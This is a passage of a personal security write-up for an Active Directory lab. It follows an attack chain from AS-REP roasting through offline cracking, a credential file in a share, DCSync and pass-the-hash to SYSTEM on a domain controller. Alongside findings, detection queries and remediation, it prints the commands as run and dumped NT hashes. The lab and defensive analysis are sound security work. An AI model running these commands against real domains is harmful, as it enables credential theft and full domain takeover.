+      <p><strong>Risk.</strong> Unauthenticated, from anywhere that can reach the KDC, and silent in the sense that nothing has to succeed on the network: the attacker leaves with an encrypted blob and attacks it on their own hardware, at whatever rate their GPU allows. Lockout policy, which is the usual answer to password guessing, does not apply to an offline attack.</p>
+      <p><strong>Recommendation.</strong> Enable pre-authentication on every account and find the exceptions with a directory query on the <code>userAccountControl</code> bit rather than by asking around. Treat any account that had it disabled as compromised and rotate it, because the hash may already be gone. One clarification worth having ready for the pushback: restricting RC4 on the account does not close this. The client chooses the encryption types it offers in the AS-REQ, so an account that still has an RC4 key can still be served etype 23. The fix is pre-authentication, not a cipher setting.</p>
+      <h3>F4. Guessable service account password (Medium)</h3>
+      <p><strong>Evidence.</strong> The AS-REP fell to a single pass of a public wordlist with hashcat mode 18200, no rules and no mask.</p>
+      <p><strong>Condition.</strong> The password was a dictionary word with four digits appended, which is the shape a person chooses when a policy asks for a letter and a number.</p>
+      <p><strong>Criteria.</strong> CWE-521, weak password requirements. Length and randomness, not composition rules, are what make an offline attack expensive.</p>
+      <p><strong>Risk.</strong> On its own, this is a credential strength problem. In this chain it is the multiplier that turned F3 from a hash into a session. The same password would also fall to a kerberoast, or to a single online attempt against any service the account can reach, so fixing F3 alone leaves the account exposed.</p>
+      <p><strong>Recommendation.</strong> Replace service account passwords with a group managed service account where the platform supports it, and otherwise with a long random secret held in a manager and rotated on a schedule. Service accounts are the population where password reuse and weak secrets concentrate, because nobody logs in as them and nobody notices.</p>
+      </div>
+    </section>
+    <section id="s4" class="card">
+      <h2>4. Detection: what a defender would have seen</h2>
+      <div class="draft-content">
+      <p>Every stage of this chain left a record. None of those records is useful without audit policy, which is the actual problem: the estate can have the logs and still be blind.</p>
+<div class="tbl-wrap"><table class="sv-table">
+<thead><tr>
+<th>Stage</th>
+<th>Event</th>
+<th>Where</th>
+<th>What to look for</th>
+</tr></thead>
+<tbody>
+<tr><td>Enumeration</td><td>AS-REQ volume</td><td>Network or KDC</td><td>many pre-authentication requests from one host across many principals</td></tr>
+<tr><td>AS-REP roast</td><td>4768</td><td>DC, Security</td><td>a TGT request with Pre-Authentication Type 0 for an account that should require it</td></tr>
+<tr><td>Cracking</td><td>none</td><td>off network</td><td>nothing to see; the hash is attacked elsewhere</td></tr>
+<tr><td>Share access</td><td>5140, 5145</td><td>DC, Security</td><td><code>svc-admin</code> reading <code>backup_credentials.txt</code></td></tr>
+<tr><td>DCSync</td><td>4662</td><td>DC, Security</td><td>AccessMask <code>0x100</code>, Properties carrying the replication GUIDs, SubjectUserName not ending in <code>$</code></td></tr>
+<tr><td>Pass-the-Hash</td><td>4624 type 3, 4776</td><td>DC, Security</td><td>an NTLM network logon for a privileged account from a workstation address</td></tr>
+<tr><td>Service creation</td><td>7045</td><td>DC, System log</td><td>a new service whose binary sits in <code>ADMIN$</code> under a random name</td></tr>
+<tr><td>ADMIN$ write</td><td>5145</td><td>DC, Security</td><td>an executable written to <code>ADMIN$</code> moments before the service starts</td></tr>
+</tbody></table></div>
+      <p>DC means the domain controller's own logs. What has to be on for any of this to exist: Account Logon auditing for 4768, 4624 and 4776, which is on by default on a domain controller; Directory Service Access auditing plus an audit SACL on the domain object for 4662, which is not; and Object Access auditing plus a SACL on the share for 5140 and 5145, which is not either. Service creation is the only row that needs no configuration at all.</p>
+      <p>A few of these deserve more than a row.</p>
+      <p><strong>The AS-REP roast is one event in a sea of them.</strong> 4768 is logged for every TGT issued, so the discriminator is the <code>Pre-Authentication Type</code> field: 0 means the request arrived without pre-authentication. For an account that requires it, that should never appear. The useful alert is not the event, it is the list of accounts where it is possible at all, which is the same list the remediation in F3 produces.</p>
+      <p><strong>4662 is the cleanest signal in the chain.</strong> With Directory Service Access auditing on and a SACL covering the replication rights on the domain object, the DCSync appears as an object access with access mask <code>0x100</code> and a <code>Properties</code> field naming <code>1131f6aa-9c07-11d1-f79f-00c04fc2dcd2</code> or <code>1131f6ad-9c07-11d1-f79f-00c04fc2dcd2</code>. The filter that makes it usable is the subject: domain controller machine accounts end in <code>$</code>, and a human account asking for replication is the anomaly. Baselines matter here, because a legitimate directory sync product will also appear and needs an explicit allowlist.</p>
+<pre class="term"><code>
+event.code:4662 and winlog.event_data.AccessMask:"0x100"
+  and winlog.event_data.Properties:(*1131f6aa-9c07-11d1-f79f-00c04fc2dcd2*
+    or *1131f6ad-9c07-11d1-f79f-00c04fc2dcd2*)
+  and not winlog.event_data.SubjectUserName:*$
+</code></pre>
+      <p>That query is written in Elastic's field names as an illustration; the field names differ in every pipeline, and the logic is the part worth copying.</p>
+      <p><strong>Correlation beats any single rule.</strong> The whole chain took minutes. One source address appearing at 4768, then at 5145 on a credential file, then at 4662, then at 7045, inside the same short window, is a higher confidence signal than any of those events alone, and it is the alert I would build first.</p>
+      <p><strong>Enumeration is the weakest of the DC-side signals.</strong> Kerbrute never authenticates, so there is no failed logon to count. What is left is volume at the network layer and the absence of matching authentication, which needs either Kerberos traffic visibility or a directory-side count of pre-authentication requests per source. I would rather say that plainly than pretend a 4768 rule covers it.</p>
+      </div>
+    </section>
+    <section id="s5" class="card">
+      <h2>5. Post-exploitation: what the access meant</h2>
+      <div class="draft-content">
+      <p>The dump was not one account's hash. It was every account in the directory, machine accounts included, along with the Kerberos keys. Three credentials had been spent to get that far; the replication request returned the domain.</p>
+      <p><strong>krbtgt is the part that outlives the incident.</strong> It is the key that signs every TGT in the domain. Holding it means a ticket can be forged for any account, with any group membership, with any expiry, and it will be accepted by every domain controller. That persistence survives a password reset of the Administrator account, of Domain Admins, of everyone. The mitigation is two rotations of the <code>krbtgt</code> password with a gap longer than the domain's maximum ticket lifetime, so that tickets signed with either old key expire. It is disruptive, it needs planning, and skipping it leaves a forged ticket valid after the report is closed.</p>
+      <p><strong>SYSTEM on a domain controller is the end of the assessment, not a step in it.</strong> On a domain controller the local accounts are domain accounts, and SYSTEM on the host can read the directory database and act with the machine account's own credentials. There is no privilege above it inside the domain, so further work would only add evidence for a conclusion already reached. In a client engagement this is where testing stops and incident response starts, because every host joined to the domain now has to be treated as reachable through policy, and the trust anchor itself has to be rebuilt rather than cleaned.</p>
+      <p><strong>What I did not do.</strong> No golden ticket, no persistence, no group policy change. In this lab all three were available within minutes of the dump. Documenting the capability and the mitigation is worth more than demonstrating it, and in a real engagement the last thing a client needs is an attacker with a reason to come back.</p>
+      </div>
+    </section>
+    <section id="s6" class="card">
+      <h2>6. ATT&amp;CK mapping</h2>
+      <div class="draft-content">
+      <p>The mapping follows the technique the evidence supports, not the tool that happened to produce it.</p>
+<div class="tbl-wrap"><table class="sv-table">
+<thead><tr>
+<th>Stage</th>
+<th>Technique</th>
+<th>ID</th>
+</tr></thead>
+<tbody>
+<tr><td>Port and service scan</td><td>Network Service Discovery</td><td>T1046</td></tr>
+<tr><td>Kerberos account enumeration</td><td>Account Discovery: Domain Account</td><td>T1087.002</td></tr>
+<tr><td>AS-REP roasting</td><td>Steal or Forge Kerberos Tickets: AS-REP Roasting</td><td>T1558.004</td></tr>
+<tr><td>Offline cracking</td><td>Brute Force: Password Cracking</td><td>T1110.002</td></tr>
+<tr><td>Share enumeration</td><td>Network Share Discovery</td><td>T1135</td></tr>
+<tr><td>Credentials in a file</td><td>Unsecured Credentials: Credentials In Files</td><td>T1552.001</td></tr>
+<tr><td>DCSync</td><td>OS Credential Dumping: DCSync</td><td>T1003.006</td></tr>
+<tr><td>Pass-the-Hash</td><td>Use Alternate Authentication Material: Pass the Hash</td><td>T1550.002</td></tr>
+<tr><td>Remote service creation</td><td>Create or Modify System Process: Windows Service</td><td>T1543.003</td></tr>
+<tr><td>Administrative share access</td><td>Remote Services: SMB/Windows Admin Shares</td><td>T1021.002</td></tr>
+</tbody></table></div>
+      </div>
+    </section>
+    <section id="s7" class="card">
+      <h2>7. The chain</h2>
+      <div class="draft-content">
+<div class="sv-graph" aria-label="Attack path graph">
+<div class="sv-graph-head"><span>Attack path</span><span class="sv-brand">SVFEAR // CHAIN</span></div>
+<pre class="sv-ascii">[ATTACKTIVEDIREC.spookysec.local] <span class="dim">domain controller, Windows Server 2019</span>
+    <span class="e">|</span>
+    <span class="e">|  no credentials, one AS-REQ per candidate name</span>
+    <span class="e">v</span>
+(7 valid accounts) <span class="dim">svc-admin and backup among them</span>
+    <span class="e">|</span>
+    <span class="e">|  AS-REP requested for svc-admin, pre-authentication disabled</span>
+    <span class="e">v</span>
+{AS-REP hash} <span class="dim">encrypted with a key derived from the account password</span>
+    <span class="e">|</span>
+    <span class="e">|  hashcat -m 18200, offline, no lockout to worry about</span>
+    <span class="e">v</span>
+(svc-admin) <span class="dim">password recovered</span>
+    <span class="e">|</span>
+    <span class="e">|  SMB share listing, backup share readable</span>
+    <span class="e">v</span>
+{backup_credentials.txt} <span class="dim">base64, decoded to a second account</span>
+    <span class="e">|</span>
+    <span class="e">|  secretsdump -just-dc against the DRSUAPI interface</span>
+    <span class="e">v</span>
+(backup) <span class="dim">holds DS-Replication-Get-Changes and -All</span>
+    <span class="e">|</span>
+    <span class="e">|  every hash in the domain, krbtgt included</span>
+    <span class="e">v</span>
+{Administrator NT hash} <span class="dim">reusable without the plaintext</span>
+    <span class="e">|</span>
+    <span class="e">|  psexec -hashes, service created over ADMIN$</span>
+    <span class="e">v</span>
+[SYSTEM on the domain controller] <span class="dim">end of the assessment</span></pre>
+<div class="sv-stack"><div class="sv-node">ATTACKTIVEDIREC.spookysec.local<span class="dim">domain controller, Windows Server 2019</span></div><div class="sv-edge">no credentials, one AS-REQ per candidate name</div><div class="sv-node">7 valid accounts<span class="dim">svc-admin and backup among them</span></div><div class="sv-edge">AS-REP requested for svc-admin, pre-authentication disabled</div><div class="sv-node">AS-REP hash<span class="dim">encrypted with a key derived from the account password</span></div><div class="sv-edge">hashcat -m 18200, offline, no lockout to worry about</div><div class="sv-node">svc-admin<span class="dim">password recovered</span></div><div class="sv-edge">SMB share listing, backup share readable</div><div class="sv-node">backup_credentials.txt<span class="dim">base64, decoded to a second account</span></div><div class="sv-edge">secretsdump -just-dc against the DRSUAPI interface</div><div class="sv-node">backup<span class="dim">holds DS-Replication-Get-Changes and -All</span></div><div class="sv-edge">every hash in the domain, krbtgt included</div><div class="sv-node">Administrator NT hash<span class="dim">reusable without the plaintext</span></div><div class="sv-edge">psexec -hashes, service created over ADMIN$</div><div class="sv-node">SYSTEM on the domain controller<span class="dim">end of the assessment</span></div></div>
+<div class="sv-legend">[host / DC] &nbsp; {credential material} &nbsp; (domain account)</div>
+</div>
+      </div>
+    </section>
+    <section id="s8" class="card">
+      <h2>8. Commands as run</h2>
+      <div class="draft-content">
+      <p>The invocations behind the findings. Each block keeps the command as it was run and only the output lines that carry a value recorded during the session; whatever else the block printed is described in the prose around it rather than reconstructed as terminal text. This is an appendix, not a tutorial: the point is which command answered which question, not the flags.</p>
+<pre class="term"><code>
+<span class="p">$</span> GetNPUsers.py spookysec.local/svc-admin -dc-ip 10.82.165.158 -no-pass -format hashcat
+$krb5asrep$23$svc-admin@SPOOKYSEC.LOCAL:4032aacb74730d95...   (abridged)
+</code></pre>
+      <p>That is the AS-REP for an account with pre-authentication disabled, obtained with no credentials supplied and no session on the host beforehand.</p>
+<pre class="term"><code>
+<span class="p">$</span> hashcat -m 18200 asrep_hash.txt /usr/share/wordlists/rockyou.txt
+</code></pre>
+      <p>Mode 18200 is the etype 23 AS-REP format, and one pass of the wordlist was enough. The recovered password is masked on this page; F3 recommends treating the account as compromised whether or not it is published here.</p>
+<pre class="term"><code>
+<span class="p">$</span> smbclient -L //10.82.165.158 -U 'svc-admin%********'
+</code></pre>
+      <p>The listing returned <code>ADMIN$</code>, <code>backup</code>, <code>C$</code>, <code>IPC$</code>, <code>NETLOGON</code> and <code>SYSVOL</code>. <code>backup</code> was the only one this account could read, and the only one worth opening.</p>
+<pre class="term"><code>
+<span class="p">$</span> smbclient //10.82.165.158/backup -U 'svc-admin%********' \
+    -c 'recurse ON; prompt OFF; mget *'
+
+<span class="p">$</span> echo 'YmFja3VwQHNwb29reXNlYy5sb2NhbDpiYWNrdXAyNTE3ODYw' | base64 -d
+</code></pre>
+      <p>The share held a single file, <code>backup_credentials.txt</code>, and its contents were that one base64 line. It decoded to <code>backup@spookysec.local</code> and the account's password, which is masked here. The encoding protected nothing: one command and no key, which is the whole of F2.</p>
+<pre class="term"><code>
+<span class="p">$</span> secretsdump.py spookysec.local/backup:'********'@10.82.165.158 \
+    -just-dc-ntlm -outputfile dcsync_dump.txt
+Administrator:500:aad3b435b51404ee...:0e0363213e37b94221497260b0bcb4fc:::
+krbtgt:502:aad3b435b51404ee...:0e2eb8158c27bed09861033026be4c21:::
+</code></pre>
+      <p>Two lines from the dump. The LM half is the standard empty value on a modern domain rather than a second secret; the NT half is the credential the last step uses. The dump also carried every other account in the directory, which is the finding, not a detail.</p>
+<pre class="term"><code>
+<span class="p">$</span> psexec.py spookysec.local/Administrator@10.82.165.158 \
+    -hashes aad3b435b51404eeaad3b435b51404ee:0e0363213e37b94221497260b0bcb4fc
+[*] Requesting shares on 10.82.165.158.....
+[*] Found writable share ADMIN$
+[*] Uploading file BneKADHE.exe
+[*] Creating service PaCR on 10.82.165.158.....
+[*] Starting service PaCR.....
+Microsoft Windows [Version 10.0.17763.1490]
+C:\Windows\system32&gt;whoami
+nt authority\system
+</code></pre>
+      <p>SYSTEM on the domain controller, from the hash rather than the password, with the service created and started over <code>ADMIN$</code>. The <code>whoami</code> is the last command on this page.</p>
+      </div>
+    </section>
+    <section id="s9" class="card">
+      <h2>9. What I would do differently</h2>
+      <div class="draft-content">
+      <p><strong>Confirm a fact from a second technique before it goes in the report.</strong> The hostname error in section 2 came from trusting a note about which script produced it. Running the script again would have taken ten seconds and cost nothing. The habit worth keeping is not "check the output", it is "name the source of every fact as it arrives".</p>
+      <p><strong>Record evidence at the moment it happens.</strong> Command, output and timestamp, captured live, not reconstructed afterwards from memory and a terminal history. Some outputs on this page are abridged for length, which is fine, but a client report cannot work from recollection at all.</p>
+      <p><strong>Cross-check enumeration with a second method while it is cheap.</strong> After kerbrute returned seven accounts, a RID cycle over anonymous SMB would have confirmed the list from an independent technique for almost no effort. Two sources agreeing is a finding; one source is a lead.</p>
+      <p><strong>Test the detection before closing.</strong> Replaying the chain with the SOC watching is the step that turns a report into an improvement. It is also the fastest way to learn that a rule never fired because the audit subcategory was off.</p>
+      <p><strong>Do not build the plan around one tool.</strong> <code>evil-winrm</code> failed on this host under Ruby 3.4, where <code>csv</code> is no longer a default gem, and <code>psexec.py</code> completed the same objective. The lesson is not that the tool is broken. It is that a chain should have two ways to finish before it needs the second one.</p>
+      <p><strong>Write the detection section earlier.</strong> Doing it changed how I rank F1. The event that proves the DCSync is one line of log with a clean discriminator, and the fact that most estates do not collect it is a bigger problem than the rights themselves.</p>
+      </div>
+    </section>
+    <section id="s10" class="card">
+      <h2>10. Remediation roadmap</h2>
+      <div class="draft-content">
+      <p>In fix order, with what each step removes from the chain.</p>
+<ol>
+  <li><strong>Remove the replication rights from every non-DC principal.</strong> This breaks the last step, and it is the only change that stops domain compromise on its own even if everything below stays as it is.</li>
+  <li><strong>Treat the domain as compromised.</strong> Rotate <code>krbtgt</code> twice with a gap longer than the maximum ticket lifetime, then privileged credentials, then every account the dump covered. This is not a fix for a finding; it is the consequence of F1 having been exploitable.</li>
+  <li><strong>Take the credentials out of the share and restrict its access.</strong> This breaks the pivot from a service account to a privileged one, and it is where the process that writes the file has to change too.</li>
+  <li><strong>Enable Kerberos pre-authentication everywhere.</strong> This breaks the unauthenticated entry point and removes the class of account that can be roasted.</li>
+  <li><strong>Replace service account passwords with managed secrets.</strong> This removes the offline attack, and it matters for every account of that type, not only the two in this chain.</li>
+  <li><strong>Turn on the audit policy in section 4 and baseline the replication rights.</strong> Without this, the first five steps are unverifiable and the next chain runs just as quietly.</li>
+</ol>
+      </div>
+    </section>
+    <section id="s11" class="card">
+      <h2>11. Tools and limits</h2>
+      <div class="draft-content">
+      <p>Tools used, in the order they were used: <code>nmap</code> with the <code>rdp-ntlm-info</code> script, <code>kerbrute</code>, Impacket <code>GetNPUsers.py</code>, <code>hashcat</code> mode 18200, <code>smbclient</code>, Impacket <code>secretsdump.py</code> and Impacket <code>psexec.py</code>.</p>
+      <p>What this write-up does not show, and would not claim. It is one host in one domain with no defences: no EDR, no SIEM, no application allowlisting and no network segmentation between the attacker and the domain controller. Nothing here measures evasion, because there was nothing to evade. A real estate adds endpoint telemetry, attack surface reduction rules, tiered administration and segmentation, and none of those were tested. The detection section is written from how these events are generated, not from a deployment I measured.</p>
+      <p>The findings are also bounded by the lab. A real domain would have more than one replication-rights holder to review, backup products that legitimately need those rights, and service accounts whose password policy is set by an application nobody can upgrade. Those are the parts that make the remediation hard, and they are exactly the parts a lab cannot rehearse.</p>
+      </div>
+    </section>
+    <section id="s12" class="card">
+      <h2>12. References</h2>
+      <div class="draft-content">
+<ul>
+  <li><a href="https://nmap.org/nsedoc/scripts/rdp-ntlm-info.html" target="_blank" rel="noopener noreferrer">rdp-ntlm-info NSE script</a>, the script documentation that describes the CredSSP and NTLM negotiation behind the hostname disclosure.</li>
+  <li><a href="https://blog.blacklanternsecurity.com/p/detecting-dcsync" target="_blank" rel="noopener noreferrer">Detecting DCSync</a>, on the 4662 fields and the replication GUIDs, and why the subject field is the discriminator.</li>
+  <li><a href="https://www.elastic.co/docs/reference/security/prebuilt-rules/rules/windows/credential_access_dcsync_replication_rights" target="_blank" rel="noopener noreferrer">Potential Credential Access via DCSync</a>, the prebuilt rule and its field names, including the machine-account exclusion.</li>
+  <li><a href="https://github.com/hashcat/hashcat/issues/2603" target="_blank" rel="noopener noreferrer">hashcat issue 2603</a> and <a href="https://github.com/hashcat/hashcat/issues/3926" target="_blank" rel="noopener noreferrer">issue 3926</a>, on why AS-REP etype 23 is mode 18200 and the AES variants need a newer hashcat.</li>
+</ul>
+      </div>
+    </section>
+    </article>
+  </div>
+<div class="art-end">
+    <a class="btn" href="writeups.html">&larr; Write-ups</a>
+    <a class="btn pri" href="administrator-htb-writeup.html">Administrator &rarr;</a>
+    <span class="sp"></span>
+    <a class="btn" href="index.html#contact">Contact</a>
+  </div>
+  <footer class="foot">
+      <p class="stamp">Last updated <time datetime="2026-12-28">28 Dec 2026</time></p>
+          <span>&copy; 2026 Ahmed Mahmoud</span>
+    <a href="index.html">Home</a>
+    <a target="_blank" rel="noopener noreferrer" href="resume.pdf?v=8718a8b474">CV</a>
+    <span class="sp"><button class="kbtn" type="button" data-cmdk><kbd>&#8984;K</kbd> search</button></span>
+  </footer>
+</main>
+<button class="up" type="button" aria-label="Back to top">&#8593;</button>
+<script src="v2.js?v=6d6c2f1583" defer></script>
+</body>
+</html>
